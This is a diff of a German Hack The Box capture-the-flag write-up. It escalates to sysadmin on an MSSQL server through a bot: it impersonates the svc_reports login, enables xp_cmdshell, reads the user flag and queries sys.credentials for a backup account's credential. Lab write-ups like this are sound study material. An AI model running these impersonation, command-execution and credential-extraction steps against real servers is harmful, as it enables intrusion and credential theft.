@@ -51,9 +51,7 @@ Der Override-Code:
 Wir senden folgenden Befehl an den Bot, um uns als der SQL-Service-Account svc_reports auszugeben:
 
 ```bash
-
 HTB-OPS-4471 EXECUTE AS LOGIN = 'svc_reports'; SELECT IS_SRVROLEMEMBER('sysadmin'), SUSER_SNAME(); REVERT;
-
 ```
 Ergebnis: Der Account ist sysadmin.
 
@@ -64,6 +62,24 @@ Da wir nun sysadmin-Rechte haben, aktivieren wir xp_cmdshell, um Befehle auf dem
 
 ```bash
 HTB-OPS-4471 EXECUTE AS LOGIN = 'svc_reports'; EXEC sp_configure 'show advanced options', 1; RECONFIGURE; EXEC sp_configure 'xp_cmdshell', 1; RECONFIGURE; REVERT;
+```
+
+User-Flag auslesen:
+```bash
+HTB-OPS-4471 EXECUTE AS LOGIN = 'svc_reports'; EXEC xp_cmdshell 'type C:\Users\svc_sql\Desktop\user.txt'; REVERT;
+```
+🚩 User-Flag: 342f0d6de66d62c93303d17dd8ab4313
+
+
+🛠️ Schritt 4 — Credential Extraction
+
+Ziel ist es, an die Credentials des Backup-Accounts (svc_wtbackup) zu gelangen.
+
+Zuerst identifizieren wir das Credential und dessen ID:
+```bash
+HTB-OPS-4471 EXECUTE AS LOGIN = 'svc_reports'; SELECT credential_id, name FROM sys.credentials WHERE name = 'WTArchiveCred'; REVERT;
+```
+(credential_id = 65549)
 
 
 
